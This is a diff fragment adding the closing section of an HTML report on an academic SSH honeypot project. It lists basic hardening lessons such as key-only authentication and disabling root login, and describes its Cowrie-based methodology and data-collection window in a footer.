+    <h2>The Internet doesn't forgive carelessness.</h2>
+    <p class="lead">None of this was sophisticated. There were no zero-days and no targeted attacks — it was the relentless, automated background noise of the Internet, testing locks 24 hours a day. The good news: <b>the defense is just as simple</b>. Almost everything we saw is stopped by basic hygiene.</p>
+    <div class="lesson">
+      <div class="lcard"><div class="ico">[01]</div><h4>Never use SSH passwords</h4><p>Key-based auth only. It instantly kills 100% of the brute-forcing that dominated this data.</p></div>
+      <div class="lcard"><div class="ico">[02]</div><h4>Disable root login</h4><p>The #1 target by far. <span class="mono">PermitRootLogin no</span> removes the attacker's primary goal.</p></div>
+      <div class="lcard"><div class="ico">[03]</div><h4>Change / filter the port</h4><p>Not real security, but it cuts the automated noise. A firewall + fail2ban handle the rest.</p></div>
+      <div class="lcard"><div class="ico">[04]</div><h4>Assume you'll be attacked</h4><p>It's not "if," it's "when" and "how many times per minute." Monitoring is not optional.</p></div>
+    </div>
+  </section>
+
+  <footer>
+    <b>METHODOLOGY</b><br>
+    Cowrie honeypot (SSH, low-interaction) · public VPS · port 22 → 2222 (NAT) · persistent systemd service.<br>
+    Window: May 23–30, 2026 · 12,045 sessions · 11,873 logins · 3,482 commands · 675 IPs.<br>
+    Cowrie text logs parsed in Python · offline geolocation (GeoLite2, approximate) · IPs masked (GDPR).<br>
+    <b>Disclaimer:</b> geolocation reflects the IP's registered network (data centers/proxies), not the operator's true origin.<br>
+    Colleague test sessions identified and excluded from analysis. · Academic project — 42 Porto.
+  </footer>
+
+</div>
+</body>
+</html>
